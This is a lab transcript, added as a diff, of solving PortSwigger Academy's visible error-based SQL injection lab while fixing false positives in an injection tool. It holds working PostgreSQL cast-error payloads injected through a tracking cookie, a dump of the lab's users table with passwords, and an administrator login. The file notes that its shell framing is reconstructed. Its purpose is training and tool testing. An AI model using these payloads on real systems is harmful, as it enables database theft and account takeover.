@@ -1,0 +1,233 @@
+# LAB-26 transcript — PortSwigger Academy "Visible error-based SQL injection".
+# The injection point is the TrackingId analytics cookie; the query results are
+# never returned, but the DBMS error text is printed on the page.
+#
+# Two instances appear below. The first (0ac900ab...) was used to find and fix
+# two false-positive bugs and to measure the target's query-length cap; it was
+# torn down by the Academy before the fixed build could finish. The second
+# (0a9300f0...) is the same lab, relaunched, and is where the fixed build ran
+# end to end and the lab was solved.
+#
+# NOTE ON THIS FILE: the tee'd logs for the runs below were written to a stale
+# scratchpad path and lost. Every [SUCCESS]/[STATS]/table block reproduced here
+# was copied from the run output as it was read at the time; the shell framing
+# around it is reconstructed.
+#
+# Code changed for this lab: hasDelimitedMarker (detection), StripEchoedMarkers
+# (utils), the compact PostgreSQL cast vector + cast_error regex, expandTextCoercion
+# (extract), buildDumpPayloads' unordered fallback (enumeration), and the new
+# --max-payload-len flag.
+
+# ===========================================================================
+# PART 1 — instance 0ac900ab04cfcbac8002305f00480082, the two false positives
+# ===========================================================================
+
+# The injection point. A single quote is a 500 with the failing statement
+# printed; doubling it is a clean 200. That is the error surface the lab is
+# named for.
+$ curl -sk -o /dev/null -w 'code=%{http_code} size=%{size_download}\n' https://<1>/ -H "Cookie: TrackingId=XlA8TvgX2RNUXpGP"
+code=200 size=11517
+$ curl -sk -o /dev/null -w 'code=%{http_code} size=%{size_download}\n' https://<1>/ -H "Cookie: TrackingId=XlA8TvgX2RNUXpGP'"
+code=500 size=2537
+$ curl -sk -o /dev/null -w 'code=%{http_code} size=%{size_download}\n' https://<1>/ -H "Cookie: TrackingId=XlA8TvgX2RNUXpGP''"
+code=200 size=11517
+
+$ curl -sk https://<1>/ -H "Cookie: TrackingId=XlA8TvgX2RNUXpGP'" | tail -c 600
+      <h4>Unterminated string literal started at position 52 in SQL SELECT * FROM tracking WHERE id = 'XlA8TvgX2RNUXpGP''. Expected  char</h4>
+
+# ---------------------------------------------------------------------------
+# RUN 1 — sqlex before any fix. WRONG. The backend is PostgreSQL; the tool
+# reports Microsoft SQL Server, "confirmed", off a payload that never ran.
+$ sqlex -u https://<1>/ --cookie 'TrackingId=XlA8TvgX2RNUXpGP' -t E -b --flush-session --threads 8 --banner --current-user --current-db
+
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[SUCCESS] 'TrackingId' is vulnerable
+  Backend  : Microsoft SQL Server
+  Technique: error-based
+  Title    : Microsoft SQL Server/Sybase AND string error-based - WHERE or HAVING clause (IN)
+  Payload  :  AND 3082 IN (SELECT ('r0oth3x49~1337~END'))--
+  Evidence : DBMS error message reflected the injected expression's result in the response body
+
+[POC] curl -sS -k -i -H 'Cookie: TrackingId=XlA8TvgX2RNUXpGP AND 3082 IN (SELECT ('\''r0oth3x49~1337~END'\''))--' 'https://<1>/'
+
+[WARNING] --banner: no working banner payload
+[WARNING] --current-user: no working current_user payload
+[WARNING] --current-db: no working current_db payload
+
+[STATS] 313 requests in 342.9s
+
+# Why it is wrong: PostgreSQL quotes the offending token back. Nothing was
+# evaluated -- the marker in the page is the payload, echoed.
+$ curl -sk https://<1>/ -H "Cookie: TrackingId=XlA8TvgX2RNUXpGP AND 3082 IN (SELECT ('r0oth3x49~1337~END'))--" | grep -i r0oth3x49
+                    <h4>ERROR: syntax error at or near "r0oth3x49"
+                    <p class=is-warning>ERROR: syntax error at or near "r0oth3x49"
+
+# FIX 1 — internal/detection/injection.go: a bare marker is no longer evidence;
+# it has to arrive delimited as ...~value~END (hasDelimitedMarker).
+
+# ---------------------------------------------------------------------------
+# RUN 2 — after fix 1. STILL WRONG, and the reason is worth keeping.
+$ sqlex -u https://<1>/ --cookie 'TrackingId=XlA8TvgX2RNUXpGP' -t E -b --flush-session --threads 8 --banner --current-user --current-db
+
+[SUCCESS] 'TrackingId' is vulnerable
+  Backend  : Microsoft SQL Server
+  Technique: error-based
+  Title    : Microsoft SQL Server/Sybase AND string error-based - WHERE or HAVING clause (IN)
+  Payload  : ' AND 3082 IN (SELECT ('r0oth3x49~1337~END'))--
+  Evidence : DBMS error message reflected the injected expression's result in the response body
+
+[STATS] 314 requests in 348.8s
+
+# With the ' prefix the app now prints its own failing statement -- and the
+# statement contains the marker, fully delimited. StripPayloadEcho missed it
+# because the echo is TRUNCATED (note the missing ")--" at the end), so it is
+# not a verbatim copy of what was sent.
+$ curl -sk https://<1>/ -H "Cookie: TrackingId=XlA8TvgX2RNUXpGP' AND 3082 IN (SELECT ('r0oth3x49~1337~END'))--" | grep -o '<h4>[^<]*'
+<h4>Unterminated string literal started at position 95 in SQL SELECT * FROM tracking WHERE id = 'XlA8TvgX2RNUXpGP' AND 3082 IN (SELECT ('r0oth3x49~1337~END')'. Expected  char
+
+# FIX 2 — internal/utils/http.go: StripEchoedMarkers. A marker preceded in the
+# response by the same text that precedes it in the payload is an echo and is
+# blanked; a marker preceded by DBMS error prose is kept.
+
+# ---------------------------------------------------------------------------
+# RUN 3 — after fix 2. Honest, and negative: the stock PostgreSQL error payload
+# is a ~150-character CHR() chain, and this target cuts its statement at 95.
+$ sqlex -u https://<1>/ --cookie 'TrackingId=XlA8TvgX2RNUXpGP' -t E -b --flush-session --threads 8 --banner --current-user --current-db
+
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[WARNING] parameter 'TrackingId' does not appear to be injectable
+
+[CRITICAL] no injectable parameters found
+
+[STATS] 348 requests in 434.3s
+
+# The cap, measured. TrackingId is emptied so the payload gets the whole budget;
+# the core is 31 chars and is padded with spaces before the comment.
+$ for n in 55 58 60 61 62 63 64 65 70; do ...; curl -sk https://<1>/ -H "Cookie: TrackingId=$P"; done
+total=55 -> ok
+total=58 -> ok
+total=60 -> ok
+total=61 -> TRUNCATED
+total=62 -> TRUNCATED
+total=63 -> TRUNCATED
+total=64 -> TRUNCATED
+total=65 -> TRUNCATED
+total=70 -> TRUNCATED
+
+# A vector that fits, found by hand and then added to the payload set:
+$ curl -sk https://<1>/ -H "Cookie: TrackingId=' AND 1=(SELECT 'x'||668*2)::INT-- " | grep -o '<h4>[^<]*'
+<h4>ERROR: invalid input syntax for type integer: "x1336"
+$ curl -sk https://<1>/ -H "Cookie: TrackingId=' AND 1=(SELECT password FROM users OFFSET 0 LIMIT 1)::INT--" | grep -o '<h4>[^<]*'
+<h4>ERROR: invalid input syntax for type integer: "bn0qp9qnukqho744btcq"
+$ curl -sk https://<1>/ -H "Cookie: TrackingId=' AND 1=(SELECT password FROM users OFFSET 1 LIMIT 1)::INT--" | grep -o '<h4>[^<]*'
+<h4>ERROR: invalid input syntax for type integer: "d4lcc2akxugcnvaiq7b3"
+
+# The Academy tore this instance down here (every request began to hang, while
+# other hosts through the same proxy answered normally). The lab was relaunched;
+# everything below is the fresh instance.
+
+# ===========================================================================
+# PART 2 — instance 0a9300f004b72e9b81956c23006c00e9, the fixed build
+# ===========================================================================
+
+# Same lab, same shape, same cap: 60 characters of payload, 61 is truncated.
+$ curl -sk https://<2>/ -H "Cookie: TrackingId=pa5FAjq6xf4bVYZz'" | grep -o '<h4>[^<]*'
+<h4>Unterminated string literal started at position 52 in SQL SELECT * FROM tracking WHERE id = 'pa5FAjq6xf4bVYZz''. Expected  char
+len=60 :: [code=200]
+len=61 :: [code=500] <h4>Unterminated string literal started at position 95 in SQL SELECT * FROM tracking WHERE id = '' AND 1=CAST((SELECT 1) AS int)                            -'. Expected  char
+
+# ---------------------------------------------------------------------------
+# RUN 4 — detection and identity, fixed build. Correct backend, 53 requests.
+$ sqlex -u https://<2>/ --cookie 'TrackingId=' -t E -b --flush-session --threads 8 --max-payload-len 60 --banner --current-user --current-db
+
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[SUCCESS] 'TrackingId' is vulnerable
+  Backend  : PostgreSQL
+  Technique: error-based
+  Title    : PostgreSQL AND error-based - WHERE or HAVING clause (compact cast)
+  Payload  : ' AND 1=(SELECT 'x'||668*2)::INT--
+  Evidence : DBMS error message reflected the injected expression's result in the response body
+
+[POC] curl -sS -k -i -H 'Cookie: TrackingId='\'' AND 1=(SELECT '\''x'\''||668*2)::INT--' 'https://0a9300f004b72e9b81956c23006c00e9.web-security-academy.net/'
+
+[INFO] banner: 'PostgreSQL 12.22 (Ubuntu 12.22-0ubuntu0.20.04.4) on x86_64-pc-linux-gnu, compiled by gcc (Ubuntu 9.4.0-1ubuntu1~20.04.2) 9.4.0, 64-bit'
+[INFO] current user: 'peter'
+[INFO] current database: 'public'
+
+[STATS] 53 requests in 79.9s
+
+# ---------------------------------------------------------------------------
+# RUN 5 — the credential dump, first attempt. --count fails: COUNT(*) is
+# already a number, the ::INT cast succeeds, and a cast that succeeds prints
+# nothing. Kept here because it is why expandTextCoercion exists.
+$ sqlex -u https://<2>/ --cookie 'TrackingId=' -t E -b --threads 8 --max-payload-len 60 -D public -T users -C 'username,password' --count --dump
+
+[INFO] table 'public.users' has 3 entries       <-- (after the fix; before it:)
+[ERROR] --count: could not retrieve entry count for public.users
+
+[STATS] 9 requests in 18.6s
+
+# FIX 3 — internal/extract/extractor.go: expandTextCoercion. Behind a bare cast
+# vector, each query payload is also offered as ('~'||payload), which forces a
+# numeric result into text so the cast fails and prints it. cast_error strips
+# the leading '~'. The plain form is still tried first because it is shorter.
+
+# FIX 4 — internal/enumeration/advance.go: buildDumpPayloads. The dump query
+# carries "ORDER BY username,password" to keep columns aligned across requests;
+# with it the payload is 86 chars and never fits. The unordered form is now
+# offered as a fallback after it.
+
+# ---------------------------------------------------------------------------
+# RUN 6 — the dump, fixed build. Whole table, 11 requests, 12 seconds.
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[SUCCESS] 'TrackingId' is vulnerable
+  Backend  : PostgreSQL
+  Technique: error-based
+  Title    : PostgreSQL AND error-based - WHERE or HAVING clause (compact cast)
+  Payload  : ' AND 1=(SELECT 'x'||668*2)::INT--
+  Evidence : DBMS error message reflected the injected expression's result in the response body
+  Source   : replayed from session file (no re-detection)
+
+[POC] curl -sS -k -i -H 'Cookie: TrackingId='\'' AND 1=(SELECT '\''x'\''||668*2)::INT--' 'https://0a9300f004b72e9b81956c23006c00e9.web-security-academy.net/'
+
+[INFO] table 'public.users' has 3 entries
+
+[INFO] dumping table 'public.users' (3 rows)
+
++---------------+----------------------+
+| username      | password             |
++---------------+----------------------+
+| administrator | 9qm7j3feoxfjy8uppksz |
+| wiener        | knhhd906mphh7yregqmv |
+| carlos        | s859t64her3bu92c35xs |
++---------------+----------------------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 11 requests in 12.1s
+
+# ---------------------------------------------------------------------------
+# GROUND TRUTH — a different payload shape, driven by hand, asking for the same
+# three facts. The vector below is not the one sqlex used (no marker, explicit
+# ||'x' where a number is expected).
+$ B=https://<2>; ask(){ curl -sk "$B/" -H "Cookie: TrackingId=' AND 1=(SELECT $1)::INT--" | grep -oE 'type integer: "[^"]*"'; }
+$ ask "username FROM users LIMIT 1"
+type integer: "administrator"
+$ ask "password FROM users LIMIT 1"
+type integer: "9qm7j3feoxfjy8uppksz"
+$ ask "COUNT(*)||'x' FROM users"
+type integer: "3x"
+
+# ---------------------------------------------------------------------------
+# SOLVE — log in as administrator with the leaked password.
+$ csrf=$(curl -sk -c jar "$B/login" | grep -oP 'name="csrf" value="\K[^"]+')
+$ curl -sk -b jar -c jar -i -X POST "$B/login" --data-urlencode "csrf=$csrf" \
+       --data-urlencode "username=administrator" --data-urlencode "password=9qm7j3feoxfjy8uppksz"
+HTTP/2 302
+location: /my-account?id=administrator
+set-cookie: session=dPMbMFuyK2nbuO2kXQhMsTIalHUm23Oy; Secure; HttpOnly; SameSite=None
+
+$ curl -sk -b jar "$B/my-account?id=administrator" | grep -o 'Your username is: [^<]*'
+Your username is: administrator
+
+$ curl -sk "$B/" | grep -o 'widgetcontainer-lab-status is-[a-z]*'
+widgetcontainer-lab-status is-solved
